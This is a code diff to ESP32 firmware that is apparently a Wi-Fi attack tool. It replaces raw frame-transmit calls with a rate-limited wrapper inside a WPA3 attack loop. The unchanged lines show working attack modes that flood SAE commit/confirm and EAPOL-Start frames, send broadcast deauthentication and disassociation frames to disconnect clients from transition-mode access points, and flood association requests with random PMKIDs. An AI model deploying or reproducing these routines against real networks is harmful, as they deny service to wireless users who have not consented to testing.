@@ -3,6 +3,7 @@
 #include "auth_manager.h"
 #include <WiFi.h>
 #include <esp_wifi.h>
+#include "radio_tx.h"  // phantom_safe_tx — enforced rate-limited TX
 #include "frames.h"
 #include "module.h"
 #include "safety.h"
@@ -34,39 +35,39 @@ static void w3_run(void *) {
     switch (w3_mode) {
       case 0:
         n = f_saeCommit(f, sta, w3_bssid);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         break;
       case 1:
         n = f_saeConfirm(f, sta, w3_bssid);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         break;
       case 2:
         n = f_saeCommit(f, sta, w3_bssid);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         n = f_saeConfirm(f, sta, w3_bssid);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         break;
       case 3:  // EAP start flood (EAP-based WPA Enterprise)
         n = f_eapolStart(f, sta, w3_bssid);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         break;
       case 4:  // Transition-mode deauth — sends unprotected deauth+disassoc
         // WPA3-Transition mode must still accept unprotected frames from WPA2 STAs.
         // This kicks WPA2 clients that may be connected to a mixed-mode AP.
         n = f_deauth(f, BC, w3_bssid, 7);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         n = f_disassoc(f, BC, w3_bssid, 8);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         // Also send SAE commit to pressure pure WPA3 clients
         n = f_saeCommit(f, sta, w3_bssid);
-        esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+        phantom_safe_tx(WIFI_IF_AP, f, n, false);
         w3_sent++;
         break;
       case 5:  // PMKID Exhaust — flood assoc requests with RSN PMKID fields
@@ -116,7 +117,7 @@ static void w3_run(void *) {
           for (int r = 0; r < 16; r++)
             f[pp++] = esp_random() & 0xFF;  // random PMKID
           n = pp;
-          esp_wifi_80211_tx(WIFI_IF_AP, f, n, false);
+          phantom_safe_tx(WIFI_IF_AP, f, n, false);
           w3_sent++;
         }
         break;
